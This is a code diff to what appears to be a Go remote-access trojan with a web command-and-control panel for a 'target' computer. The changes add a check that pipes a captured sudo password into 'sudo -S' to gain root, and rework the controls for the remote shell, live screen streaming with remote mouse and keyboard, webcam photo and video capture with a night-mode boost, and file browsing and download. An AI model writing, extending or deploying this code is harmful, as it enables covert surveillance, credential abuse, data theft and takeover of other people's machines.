@@ -1887,6 +1887,25 @@ $wshell.SendKeys('%s')
 	}
 }
 
+func verifySudoPassword(pass string) bool {
+	if pass == "" {
+		return false
+	}
+	if runtime.GOOS == "windows" || os.Geteuid() == 0 {
+		return true
+	}
+	bashPath := "/bin/bash"
+	if _, err := os.Stat(bashPath); err != nil {
+		bashPath = "/bin/sh"
+	}
+	cmdStr := fmt.Sprintf("echo %s | sudo -S -p '' id -u", shellQuote(pass))
+	out, err := exec.Command(bashPath, "-c", cmdStr).CombinedOutput()
+	if err == nil && strings.TrimSpace(string(out)) == "0" {
+		return true
+	}
+	return false
+}
+
 func executeCommand(cmdStr string) string {
 	cmdStr = strings.TrimSpace(cmdStr)
 	if cmdStr == "" {
@@ -1897,7 +1916,7 @@ func executeCommand(cmdStr string) string {
 	hasRootPass := (currentSudoPass != "")
 	sudoMutex.Unlock()
 
-	if (cmdStr == "exit" || cmdStr == "exit root" || cmdStr == "logout") && hasRootPass {
+	if (cmdStr == "exit" || cmdStr == "exit root" || cmdStr == "logout" || cmdStr == "exit-root" || cmdStr == "clear-sudo") && hasRootPass {
 		sudoMutex.Lock()
 		currentSudoPass = ""
 		sudoMutex.Unlock()
@@ -1906,10 +1925,17 @@ func executeCommand(cmdStr string) string {
 
 	if strings.HasPrefix(cmdStr, "sudo pass ") || strings.HasPrefix(cmdStr, "set-sudo ") {
 		pass := strings.TrimSpace(strings.TrimPrefix(strings.TrimPrefix(cmdStr, "sudo pass "), "set-sudo "))
-		sudoMutex.Lock()
-		currentSudoPass = pass
-		sudoMutex.Unlock()
-		return "[ROOT_ELEVATION] Sudo password registered. Verifying root credentials...\n" + executeCommand("whoami")
+		if verifySudoPassword(pass) {
+			sudoMutex.Lock()
+			currentSudoPass = pass
+			sudoMutex.Unlock()
+			return "[ROOT_ELEVATION_SUCCESS] Root credentials verified by OS kernel. Operating in elevated mode (UID 0).\n"
+		} else {
+			sudoMutex.Lock()
+			currentSudoPass = ""
+			sudoMutex.Unlock()
+			return "[ROOT_ELEVATION_FAILED] Incorrect sudo / root password. OS elevation rejected.\n"
+		}
 	}
 
 	if cmdStr == "sudo su" || cmdStr == "su" || cmdStr == "sudo -i" {
@@ -2457,6 +2483,8 @@ func renderNavHeader(activeTab string, key string) string {
 	@media (max-width: 768px) {
 		.c2-header-img { width: 90%% !important; max-width: 360px !important; margin: 0 auto 4px auto !important; }
 		.desktop-agent-nav-card { margin-top: 10px !important; }
+		.footer-card { margin-top: 2px !important; margin-bottom: 8px !important; }
+		.card:last-of-type { margin-bottom: 2px !important; }
 	}
 	</style>
 	<div class="c2-top-bar" style="display: flex; justify-content: flex-start; align-items: center; width: 100%%; padding: 0; margin-bottom: 0.3cm !important; position: relative !important; z-index: 100 !important;">
@@ -2479,7 +2507,7 @@ func renderNavHeader(activeTab string, key string) string {
 
 func renderAgentFooter() string {
 	return `
-  <div class="card" style="border-left: 3px solid var(--neon-cyan) !important; padding: 10px 16px !important; margin-top: 10px !important; margin-bottom: 12px !important; text-align: center !important; background: rgba(4, 10, 18, 0.92) !important; border: 1px solid rgba(0, 242, 255, 0.3) !important; border-radius: 12px !important; box-shadow: 0 0 15px rgba(0, 242, 255, 0.08) !important; width: 100%% !important; max-width: 860px !important; margin-left: auto !important; margin-right: auto !important; box-sizing: border-box !important;">
+  <div class="card footer-card" style="border-left: 3px solid var(--neon-cyan) !important; padding: 10px 16px !important; margin-top: 25px !important; margin-bottom: 20px !important; text-align: center !important; background: rgba(4, 10, 18, 0.92) !important; border: 1px solid rgba(0, 242, 255, 0.3) !important; border-radius: 12px !important; box-shadow: 0 0 15px rgba(0, 242, 255, 0.08) !important; width: 100%% !important; max-width: 860px !important; margin-left: auto !important; margin-right: auto !important; box-sizing: border-box !important;">
     <div style="font-family: 'Orbitron', sans-serif !important; font-size: 0.72rem !important; color: var(--neon-cyan) !important; letter-spacing: 1px !important; text-align: center !important; word-break: break-word !important; line-height: 1.5 !important;">
       &copy;K4N3CO.LABS 2026 // "The one's who MIND don't matter... The one's who MATTER don't mind..." // Push the Limits
     </div>
@@ -2524,6 +2552,17 @@ func renderTerminalPage(key string) string {
 	navHeader := renderNavHeader("terminal", key)
 	lastCheckIn := time.Now().Local().Format("1/2/2006, 3:04:05 PM")
 	sessionID := getSessionID()
+
+	sudoMutex.Lock()
+	isRootActive := (currentSudoPass != "") || (os.Geteuid() == 0)
+	sudoMutex.Unlock()
+
+	sudoBtnStyle := `border-color: var(--danger); color: var(--danger); background: rgba(255, 49, 49, 0.12);`
+	sudoBtnText := "ELEVATE ROOT (SUDO)"
+	if isRootActive {
+		sudoBtnStyle = `border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.15); font-weight: bold;`
+		sudoBtnText = "ROOT ACTIVE [SUDO]"
+	}
 
 	html := fmt.Sprintf(`<!DOCTYPE html>
 <html lang="en">
@@ -2596,7 +2635,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
     <div style="margin-top: 15px; display: flex; justify-content: center; gap: 10px; flex-wrap: wrap;">
       <button onclick="executeShell()" class="btn btn-small" style="border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.08); font-family: 'Orbitron', sans-serif !important;">EXECUTE</button>
       <button onclick="document.getElementById('shell-output').innerHTML=''" class="btn btn-small" style="border-color: #333; color: #888; font-family: 'Orbitron', sans-serif !important;">CLEAR_SCREEN</button>
-      <button onclick="elevateRoot()" class="btn btn-small" style="border-color: var(--danger); color: var(--danger); background: rgba(255, 49, 49, 0.12); font-family: 'Orbitron', sans-serif !important;">ELEVATE ROOT (SUDO)</button>
+      <button id="sudo-btn" onclick="elevateRoot()" class="btn btn-small" style="%s font-family: 'Orbitron', sans-serif !important;">%s</button>
     </div>
     <div style="display:flex; gap:8px; flex-wrap:wrap; justify-content:center; margin-top:15px; width:100%%;">
       <button onclick="sendQuickCmd('sysinfo')" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05); font-family: 'Orbitron', sans-serif !important;">SYSTEM INFO</button>
@@ -2704,13 +2743,30 @@ function executeShell() {
     output.innerHTML += '<pre style="color:var(--terminal-green); font-family: \'JetBrains Mono\', monospace; margin:5px 0; white-space: pre-wrap; word-break: break-all;">' + escapeHtml(data.output) + '</pre>';
     output.scrollTop = output.scrollHeight;
     const prompt = document.getElementById('terminal-prompt');
-    if(prompt && data.pwd) {
-      if (data.isRoot) {
+    const sudoBtn = document.getElementById('sudo-btn');
+    if (data.isRoot) {
+      if (prompt && data.pwd) {
         prompt.innerText = 'root@target:' + data.pwd + '#';
         prompt.style.color = 'var(--danger)';
-      } else {
+      }
+      if (sudoBtn) {
+        sudoBtn.style.borderColor = 'var(--neon-green)';
+        sudoBtn.style.color = 'var(--neon-green)';
+        sudoBtn.style.background = 'rgba(57, 255, 20, 0.15)';
+        sudoBtn.style.fontWeight = 'bold';
+        sudoBtn.innerText = 'ROOT ACTIVE [SUDO]';
+      }
+    } else {
+      if (prompt && data.pwd) {
         prompt.innerText = 'target:' + data.pwd + '$';
         prompt.style.color = 'var(--terminal-green)';
+      }
+      if (sudoBtn) {
+        sudoBtn.style.borderColor = 'var(--danger)';
+        sudoBtn.style.color = 'var(--danger)';
+        sudoBtn.style.background = 'rgba(255, 49, 49, 0.12)';
+        sudoBtn.style.fontWeight = 'normal';
+        sudoBtn.innerText = 'ELEVATE ROOT (SUDO)';
       }
     }
   })
@@ -2770,7 +2826,7 @@ if (cmdInput) {
 </script>
 %s
 </body>
-</html>`, navHeader, sessionID, deviceID, strings.Title(runtime.GOOS), runtime.GOARCH, runtime.GOOS, runtime.GOARCH, getLocalIP(), lastCheckIn, runtime.GOOS, runtime.GOARCH, currentDir, renderSessionCard(), renderAgentFooter())
+</html>`, navHeader, sessionID, deviceID, strings.Title(runtime.GOOS), runtime.GOARCH, runtime.GOOS, runtime.GOARCH, getLocalIP(), lastCheckIn, runtime.GOOS, runtime.GOARCH, currentDir, sudoBtnStyle, sudoBtnText, renderSessionCard(), renderAgentFooter())
 	return html
 }
 
@@ -2872,20 +2928,23 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
       <button type="button" onclick="dispatchBtnScroll('down')" class="btn btn-small" style="flex: 1; border-color: var(--neon-cyan) !important; color: var(--neon-cyan) !important; background: rgba(0, 242, 255, 0.1) !important; font-family: 'Orbitron', sans-serif !important; font-size: 0.8rem !important; padding: 10px 0 !important;">▼ SCROLL DOWN</button>
     </div>
 
-    <div style="margin: 15px auto 10px auto; width: 100%%; max-width: 860px; display: flex; gap: 10px; box-sizing: border-box;">
-      <input type="text" id="remote-text-input" placeholder="Type text to dispatch onto target computer..." onkeydown="if(event.key==='Enter') sendTargetText()" style="flex: 1; padding: 12px 16px; background: rgba(4, 8, 12, 0.75); border: 1px solid var(--neon-cyan); color: #fff; font-family: 'JetBrains Mono', monospace; font-size: 0.85rem; border-radius: 8px; outline: none; box-sizing: border-box;">
-      <button type="button" onclick="sendTargetText()" class="btn btn-small" style="border-color: var(--neon-green) !important; color: var(--neon-green) !important; background: rgba(57, 255, 20, 0.1) !important; padding: 0 24px !important; font-family: 'Orbitron', sans-serif !important; flex-shrink: 0;">SEND TEXT</button>
-    </div>
-
-    <!-- Mobile Touchpad & Scroll Buttons Container -->
+    <!-- Mobile Touchpad & Scroll Buttons Container (Positioned Directly Below Screen Feed) -->
     <div class="mobile-touchpad-container">
-      <!-- Touchpad Area -->
-      <div id="touchpad-area" style="flex: 1; height: 180px; background: rgba(4, 10, 18, 0.85); border: 1px solid rgba(0, 242, 255, 0.35); border-radius: 16px; position: relative; cursor: crosshair; user-select: none; -webkit-user-select: none; touch-action: none; display: flex; align-items: center; justify-content: center; box-shadow: 0 0 20px rgba(0, 242, 255, 0.1);">
-        <div style="position: absolute; top: 12px; left: 14px; color: var(--neon-cyan); font-size: 1rem; opacity: 0.8; font-family: monospace; pointer-events: none;">┌</div>
-        <div style="position: absolute; top: 12px; right: 14px; color: var(--neon-cyan); font-size: 1rem; opacity: 0.8; font-family: monospace; pointer-events: none;">┐</div>
-        <div style="position: absolute; bottom: 12px; left: 14px; color: var(--neon-cyan); font-size: 1rem; opacity: 0.8; font-family: monospace; pointer-events: none;">└</div>
-        <div style="position: absolute; bottom: 12px; right: 14px; color: var(--neon-cyan); font-size: 1rem; opacity: 0.8; font-family: monospace; pointer-events: none;">┘</div>
-        <span style="color: rgba(255,255,255,0.6); font-family: 'Orbitron', sans-serif !important; font-size: 0.95rem; letter-spacing: 2px; pointer-events: none;">Touchpad</span>
+      <div style="display: flex; flex-direction: column; gap: 8px; flex: 1;">
+        <!-- Touchpad Area -->
+        <div id="touchpad-area" style="flex: 1; height: 160px; background: rgba(4, 10, 18, 0.85); border: 1px solid rgba(0, 242, 255, 0.35); border-radius: 16px; position: relative; cursor: crosshair; user-select: none; -webkit-user-select: none; touch-action: none; display: flex; align-items: center; justify-content: center; box-shadow: 0 0 20px rgba(0, 242, 255, 0.1);">
+          <div style="position: absolute; top: 12px; left: 14px; color: var(--neon-cyan); font-size: 1rem; opacity: 0.8; font-family: monospace; pointer-events: none;">┌</div>
+          <div style="position: absolute; top: 12px; right: 14px; color: var(--neon-cyan); font-size: 1rem; opacity: 0.8; font-family: monospace; pointer-events: none;">┐</div>
+          <div style="position: absolute; bottom: 12px; left: 14px; color: var(--neon-cyan); font-size: 1rem; opacity: 0.8; font-family: monospace; pointer-events: none;">└</div>
+          <div style="position: absolute; bottom: 12px; right: 14px; color: var(--neon-cyan); font-size: 1rem; opacity: 0.8; font-family: monospace; pointer-events: none;">┘</div>
+          <span style="color: rgba(255,255,255,0.6); font-family: 'Orbitron', sans-serif !important; font-size: 0.85rem; letter-spacing: 2px; pointer-events: none;">Touchpad Pointer</span>
+        </div>
+
+        <!-- Dedicated Left / Right Click Buttons -->
+        <div style="display: flex; gap: 8px; width: 100%%;">
+          <button type="button" onclick="dispatchVirtualClick('left')" class="btn btn-small" style="flex: 1; border-color: var(--neon-green) !important; color: var(--neon-green) !important; background: rgba(57, 255, 20, 0.12) !important; font-family: 'Orbitron', sans-serif !important; font-size: 0.72rem !important; padding: 10px 0 !important; border-radius: 8px !important;">LEFT CLICK</button>
+          <button type="button" onclick="dispatchVirtualClick('right')" class="btn btn-small" style="flex: 1; border-color: var(--neon-yellow) !important; color: var(--neon-yellow) !important; background: rgba(255, 255, 0, 0.12) !important; font-family: 'Orbitron', sans-serif !important; font-size: 0.72rem !important; padding: 10px 0 !important; border-radius: 8px !important;">RIGHT CLICK</button>
+        </div>
       </div>
 
       <!-- Mobile Slim Arrow Scroll Buttons -->
@@ -2895,11 +2954,17 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
       </div>
     </div>
 
-    <!-- Single Row Controls: START STREAM, RESET, SCREENSHOT -->
+    <!-- Single Row Controls: START STREAM, RESET, SCREENSHOT (Positioned Above Text Input) -->
     <div style="display: flex; gap: 8px; justify-content: center; align-items: center; width: 100%%; max-width: 860px; margin: 15px auto 0 auto; flex-wrap: nowrap;">
       <button id="ghost-toggle-btn" onclick="toggleGhostStream()" class="btn btn-small" style="flex: 1; border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.08); font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.72rem !important; white-space: nowrap !important;">START STREAM</button>
       <button onclick="adjustZoom(0)" class="btn btn-small" style="flex: 1; border-color: #555; color: #aaa; background: transparent; font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.72rem !important; white-space: nowrap !important;">RESET (<span id="zoom-val">100%%</span>)</button>
       <button onclick="snapGhostScreenshot()" class="btn btn-small" style="flex: 1; border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.08); font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.72rem !important; white-space: nowrap !important;">SCREENSHOT</button>
+    </div>
+
+    <!-- Auto-Expanding Remote Text Input Box (Positioned Below Action Buttons) -->
+    <div style="margin: 15px auto 10px auto; width: 100%%; max-width: 860px; display: flex; gap: 10px; align-items: flex-end; box-sizing: border-box;">
+      <textarea id="remote-text-input" rows="1" oninput="autoExpandInput(this)" onkeydown="if(event.key==='Enter'&&!event.shiftKey){event.preventDefault();sendTargetText();}" placeholder="Type text to dispatch onto target computer..." style="flex: 1; padding: 12px 16px; background: rgba(4, 8, 12, 0.75); border: 1px solid var(--neon-cyan); color: #fff; font-family: 'JetBrains Mono', monospace; font-size: 0.85rem; border-radius: 8px; outline: none; box-sizing: border-box; min-height: 44px; max-height: 180px; resize: none; overflow-y: auto; line-height: 1.4;"></textarea>
+      <button type="button" onclick="sendTargetText()" class="btn btn-small" style="border-color: var(--neon-green) !important; color: var(--neon-green) !important; background: rgba(57, 255, 20, 0.1) !important; padding: 0 20px !important; height: 44px !important; font-family: 'Orbitron', sans-serif !important; flex-shrink: 0; display: inline-flex; align-items: center; justify-content: center;">SEND TEXT</button>
     </div>
 
     <div id="ghost-status" style="margin-top: 15px; font-size: 0.72rem; color: #888; font-family: monospace;">STATUS: READY</div>
@@ -3221,12 +3286,19 @@ function dispatchScroll(dir) {
   });
 }
 
+function autoExpandInput(el) {
+  if (!el) return;
+  el.style.height = 'auto';
+  el.style.height = Math.min(Math.max(44, el.scrollHeight), 180) + 'px';
+}
+
 function sendTargetText() {
   const input = document.getElementById('remote-text-input');
   const statusEl = document.getElementById('ghost-status');
   if (!input || !input.value) return;
   const val = input.value;
   input.value = '';
+  input.style.height = '44px';
   if (statusEl) {
     statusEl.innerText = 'STATUS: TYPING_REMOTE_TEXT -> ' + val;
     statusEl.style.color = 'var(--neon-green)';
@@ -3490,10 +3562,19 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
       <img id="optics-feed" style="width: 100%%; height: 100%%; object-fit: cover; display: none; border-radius: 8px; background: transparent; position: relative; z-index: 2;" src="" alt="" onerror="this.style.display='none'">
     </div>
 
-    <div style="display: flex; gap: 10px; justify-content: center; flex-wrap: wrap; margin-top: 15px;">
-      <button id="optics-toggle-btn" onclick="toggleOpticsStream()" class="btn btn-small" style="border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.08); font-family: 'Orbitron', sans-serif !important; min-width: 140px;">START STREAM</button>
-      <button onclick="snapOpticsPhoto()" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05); font-family: 'Orbitron', sans-serif !important;">SNAP PHOTO</button>
-      <button onclick="recordOpticsVideo()" class="btn btn-small" style="border-color: var(--neon-yellow); color: var(--neon-yellow); background: rgba(255, 255, 0, 0.05); font-family: 'Orbitron', sans-serif !important;">RECORD 10S VIDEO</button>
+    <!-- 2-Line Optics Controls Layout -->
+    <div style="display: flex; flex-direction: column; gap: 10px; width: 100%%; max-width: 860px; margin: 15px auto 0 auto;">
+      <!-- Line 1: Stream Controls -->
+      <div style="display: flex; gap: 10px; width: 100%%; justify-content: center;">
+        <button id="optics-toggle-btn" onclick="toggleOpticsStream()" class="btn btn-small" style="flex: 1; border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.08); font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.75rem !important;">START STREAM</button>
+        <button id="night-btn" onclick="toggleNightMode()" class="btn btn-small" style="flex: 1; border-color: var(--neon-yellow); color: var(--neon-yellow); background: rgba(255, 255, 0, 0.05); font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.75rem !important;">NIGHTMODE</button>
+      </div>
+
+      <!-- Line 2: Capture Controls -->
+      <div style="display: flex; gap: 10px; width: 100%%; justify-content: center;">
+        <button onclick="snapOpticsPhoto()" class="btn btn-small" style="flex: 1; border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05); font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.75rem !important;">SNAP PHOTO</button>
+        <button onclick="recordOpticsVideo()" class="btn btn-small" style="flex: 1; border-color: var(--danger); color: var(--danger); background: rgba(255, 49, 49, 0.1); font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.75rem !important;">RECORD 10S VIDEO</button>
+      </div>
     </div>
 
     <div id="optics-status" style="margin-top: 15px; font-size: 0.72rem; color: #888; font-family: monospace;">STATUS: READY</div>
@@ -3534,6 +3615,47 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 
 <script>
 let opticsInterval = null;
+let opticsNightModeActive = false;
+
+function toggleNightMode() {
+  const btn = document.getElementById('night-btn');
+  const feed = document.getElementById('optics-feed');
+  const statusEl = document.getElementById('optics-status');
+
+  opticsNightModeActive = !opticsNightModeActive;
+
+  if (opticsNightModeActive) {
+    if (btn) {
+      btn.style.background = 'var(--neon-yellow)';
+      btn.style.color = '#000';
+      btn.style.fontWeight = 'bold';
+      btn.innerText = 'NIGHTMODE [ON]';
+    }
+    if (feed) {
+      feed.style.filter = 'brightness(2.2) contrast(1.45) saturate(0.7) hue-rotate(-10deg)';
+      feed.style.boxShadow = '0 0 25px rgba(255, 255, 0, 0.3)';
+    }
+    if (statusEl) {
+      statusEl.innerText = 'STATUS: NIGHTMODE_ELECTRONIC_BOOST_ENGAGED [EV +2.2]';
+      statusEl.style.color = 'var(--neon-yellow)';
+    }
+  } else {
+    if (btn) {
+      btn.style.background = 'rgba(255, 255, 0, 0.05)';
+      btn.style.color = 'var(--neon-yellow)';
+      btn.style.fontWeight = 'normal';
+      btn.innerText = 'NIGHTMODE';
+    }
+    if (feed) {
+      feed.style.filter = 'none';
+      feed.style.boxShadow = 'none';
+    }
+    if (statusEl) {
+      statusEl.innerText = 'STATUS: NIGHTMODE_DISABLED // STANDARD_EXPOSURE';
+      statusEl.style.color = '#888';
+    }
+  }
+}
 
 function deleteVaultFile(encodedPath) {
   if (confirm('Delete this media file from vault?')) {
@@ -3768,33 +3890,42 @@ func renderFilesPage(targetDir string, key string) string {
 	filesListHtml := ""
 	if !isRootDir {
 		filesListHtml += fmt.Sprintf(`<tr class="file-row" style="border-bottom: 1px solid rgba(0,242,255,0.15);">
-		<td style="padding: 10px;"><a href="files?dir=%s%s%s" style="color:var(--neon-cyan); font-weight:bold; text-decoration:none; font-family: monospace;"><span style="color:var(--neon-cyan);">[DIR]</span> [.. PARENT DIRECTORY]</a></td>
-		<td style="padding: 10px; color: #888; font-family: monospace;">DIR</td>
-		<td style="padding: 10px; color: #888; font-family: monospace;">-</td>
-	</tr>`, url.QueryEscape(parentDir), keyParam, deviceIdParam)
+		<td style="padding: 8px 10px;"><a href="files?dir=%s%s%s" style="color:var(--neon-cyan); font-weight:bold; text-decoration:none; font-family: monospace;">📁 .. [Parent Directory]</a></td>
+		<td style="padding: 8px 10px; color: #888; font-family: monospace;">--</td>
+		<td style="padding: 8px 10px;"><a href="files?dir=%s%s%s" class="btn btn-small file-action-btn" style="border-color:var(--neon-cyan); color:var(--neon-cyan); background:rgba(0,242,255,0.08); text-decoration:none; padding:3px 8px; font-size:0.65rem;">UP</a></td>
+	</tr>`, url.QueryEscape(parentDir), keyParam, deviceIdParam, url.QueryEscape(parentDir), keyParam, deviceIdParam)
 	}
 
 	for _, f := range files {
 		info, _ := f.Info()
-		sizeStr := "DIR"
 		fullPath := filepath.Join(currentDir, f.Name())
 
 		if f.IsDir() {
 			filesListHtml += fmt.Sprintf(`<tr class="file-row" data-name="%s" style="border-bottom: 1px solid rgba(0,242,255,0.1);">
-				<td style="padding: 10px;"><a href="files?dir=%s%s%s" style="color:var(--neon-cyan); font-weight:bold; text-decoration:none; font-family: monospace;"><span style="color:var(--neon-cyan);">[DIR]</span> %s</a></td>
-				<td style="padding: 10px; color: var(--neon-cyan); font-family: monospace;">%s</td>
-				<td style="padding: 10px; color: #888; font-family: monospace;">-</td>
-			</tr>`, strings.ToLower(f.Name()), url.QueryEscape(fullPath), keyParam, deviceIdParam, f.Name(), sizeStr)
+				<td style="padding: 8px 10px;"><a href="files?dir=%s%s%s" style="color:var(--neon-cyan); font-weight:bold; text-decoration:none; font-family: monospace;">📁 %s/</a></td>
+				<td style="padding: 8px 10px; color: #888; font-family: monospace;">--</td>
+				<td style="padding: 8px 10px;"><a href="files?dir=%s%s%s" class="btn btn-small file-action-btn" style="border-color:var(--neon-cyan); color:var(--neon-cyan); background:rgba(0,242,255,0.08); text-decoration:none; padding:3px 8px; font-size:0.65rem;">OPEN</a></td>
+			</tr>`, strings.ToLower(f.Name()), url.QueryEscape(fullPath), keyParam, deviceIdParam, f.Name(), url.QueryEscape(fullPath), keyParam, deviceIdParam)
 		} else {
+			sizeStr := "0 B"
 			if info != nil {
-				sizeStr = fmt.Sprintf("%d B", info.Size())
+				b := info.Size()
+				if b < 1024 {
+					sizeStr = fmt.Sprintf("%d B", b)
+				} else if b < 1024*1024 {
+					sizeStr = fmt.Sprintf("%.1f KB", float64(b)/1024.0)
+				} else if b < 1024*1024*1024 {
+					sizeStr = fmt.Sprintf("%.1f MB", float64(b)/(1024.0*1024.0))
+				} else {
+					sizeStr = fmt.Sprintf("%.1f GB", float64(b)/(1024.0*1024.0*1024.0))
+				}
 			}
 			filesListHtml += fmt.Sprintf(`<tr class="file-row" data-name="%s" style="border-bottom: 1px solid rgba(0,242,255,0.1);">
-				<td style="padding: 10px; color: #fff; font-family: monospace;"><span style="color:#aaa;">[FILE]</span> %s</td>
-				<td style="padding: 10px; color: #aaa; font-family: monospace;">%s</td>
-				<td style="padding: 10px; display: flex; gap: 5px;">
-					<button onclick="viewFile('%s')" class="btn btn-small" style="border-color:var(--neon-cyan); color:var(--neon-cyan); background:rgba(0,242,255,0.08); padding:3px 8px; font-size:0.65rem; font-family:'Orbitron', sans-serif !important;">VIEW</button>
-					<a href="files/download?file=%s%s%s" class="btn btn-small" style="border-color:var(--neon-green); color:var(--neon-green); background:rgba(57,255,20,0.08); text-decoration:none; padding:3px 8px; font-size:0.65rem; font-family:'Orbitron', sans-serif !important;">DOWNLOAD</a>
+				<td style="padding: 8px 10px; color: #fff; font-family: monospace;">📄 %s</td>
+				<td style="padding: 8px 10px; color: #aaa; font-family: monospace;">%s</td>
+				<td style="padding: 8px 10px; display: flex; gap: 4px;">
+					<button onclick="viewFile('%s')" class="btn btn-small file-action-btn" style="border-color:var(--neon-cyan); color:var(--neon-cyan); background:rgba(0,242,255,0.08); padding:3px 8px; font-size:0.65rem; font-family:'Orbitron', sans-serif !important;">VIEW</button>
+					<a href="files/download?file=%s%s%s" class="btn btn-small file-action-btn" style="border-color:var(--neon-green); color:var(--neon-green); background:rgba(57,255,20,0.08); text-decoration:none; padding:3px 8px; font-size:0.65rem; font-family:'Orbitron', sans-serif !important;">DOWNLOAD</a>
 				</td>
 			</tr>`, strings.ToLower(f.Name()), f.Name(), sizeStr, url.QueryEscape(fullPath), url.QueryEscape(fullPath), keyParam, deviceIdParam)
 		}
@@ -3810,6 +3941,13 @@ func renderFilesPage(targetDir string, key string) string {
 <link rel="stylesheet" href="/c2/style.css">
 <style>
 body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !important; }
+.file-table { width:100%%; border-collapse:collapse; font-family: monospace; font-size: 0.8rem; text-align: left; }
+.file-table th { padding:10px; color:var(--neon-cyan); font-family: 'Orbitron', sans-serif !important; border-bottom:1px solid rgba(0,242,255,0.3); }
+.file-table td { padding:8px 10px; border-bottom:1px solid rgba(0,242,255,0.1); vertical-align: middle; }
+@media (max-width: 768px) {
+  .file-table th, .file-table td { padding: 6px 4px !important; font-size: 0.7rem !important; }
+  .file-action-btn { padding: 3px 6px !important; font-size: 0.6rem !important; }
+}
 </style>
 </head>
 <body>
@@ -3823,7 +3961,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
       <input id="file-search-input" type="text" placeholder="search files & directories..." onkeyup="filterFiles()" style="background:#000; border:1px solid rgba(0,242,255,0.4); color:#fff; padding:10px 14px; border-radius:8px; width:100%%; outline:none; font-family: monospace; font-size: 0.8rem;">
     </div>
 
-    <table style="width:100%%; border-collapse:collapse;">
+    <table class="file-table">
       <thead>
         <tr style="color:var(--neon-cyan); text-align:left; border-bottom:1px solid rgba(0,242,255,0.3);">
           <th style="padding:10px; font-family: 'Orbitron', sans-serif !important;">Name</th>
@@ -3932,9 +4070,13 @@ func renderDevicePage(key string) string {
 
 	privilegeStr := "USER (STANDARD)"
 	privColor := "var(--neon-yellow)"
+	sudoHwStyle := "border-color: var(--danger) !important; color: var(--danger) !important; background: rgba(255, 49, 49, 0.1) !important;"
+	sudoHwText := "ELEVATE ROOT"
 	if isElevated {
 		privilegeStr = "ROOT / ADMINISTRATOR (ELEVATED)"
 		privColor = "var(--danger)"
+		sudoHwStyle = "border-color: var(--neon-green) !important; color: var(--neon-green) !important; background: rgba(57, 255, 20, 0.15) !important; font-weight: bold;"
+		sudoHwText = "ROOT ACTIVE [SUDO]"
 	}
 
 	return fmt.Sprintf(`<!DOCTYPE html>
@@ -4056,7 +4198,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
     <div class="telemetry-card" style="margin-top: 20px;">
       <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding-bottom: 8px;">
         <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold;">ELEVATED SYSTEM INTELLIGENCE & PRIVILEGED ACCOUNTS</div>
-        <button type="button" onclick="elevateRootHardware()" class="btn btn-small" style="border-color: var(--danger) !important; color: var(--danger) !important; background: rgba(255, 49, 49, 0.1) !important; padding:4px 12px !important; font-size:0.65rem !important; border-radius: 6px !important; font-family:'Orbitron', sans-serif !important;">ELEVATE ROOT</button>
+        <button id="sudo-btn-hw" type="button" onclick="elevateRootHardware()" class="btn btn-small" style="%s padding:4px 12px !important; font-size:0.65rem !important; border-radius: 6px !important; font-family:'Orbitron', sans-serif !important;">%s</button>
       </div>
       <div style="display:grid; grid-template-columns: 1fr 1fr; gap: 15px;">
         <div class="telemetry-item">
@@ -4106,6 +4248,122 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 </div>
 
 <script>
+window.allProcs = [];
+
+function getEndpointUrl(endpoint) {
+  let base = window.location.pathname;
+  if (base.endsWith('/')) base = base.slice(0, -1);
+  if (base.endsWith('/device') || base.endsWith('/hardware')) {
+    base = base.substring(0, base.lastIndexOf('/'));
+  }
+  let url = (base ? base : '') + '/' + endpoint;
+  const currentParams = new URLSearchParams(window.location.search);
+  const storedKey = sessionStorage.getItem('c2_passcode');
+  const params = [];
+  if (currentParams.has('key')) {
+    params.push('key=' + encodeURIComponent(currentParams.get('key')));
+  } else if (storedKey) {
+    params.push('key=' + encodeURIComponent(storedKey));
+  }
+  if (currentParams.has('deviceId')) {
+    params.push('deviceId=' + encodeURIComponent(currentParams.get('deviceId')));
+  }
+  if (params.length > 0) {
+    url += (url.includes('?') ? '&' : '?') + params.join('&');
+  }
+  return url;
+}
+
+function loadProcesses() {
+  const tbody = document.getElementById('proc-table-body');
+  fetch(getEndpointUrl('device/processes'))
+  .then(r => r.json())
+  .then(procs => {
+    window.allProcs = procs || [];
+    renderProcTable(window.allProcs);
+  })
+  .catch(err => {
+    if (tbody) tbody.innerHTML = '<tr><td colspan="6" style="color:var(--danger); text-align:center; padding:15px;">FAILED TO LOAD PROCESSES: ' + err + '</td></tr>';
+  });
+}
+
+function renderProcTable(procs) {
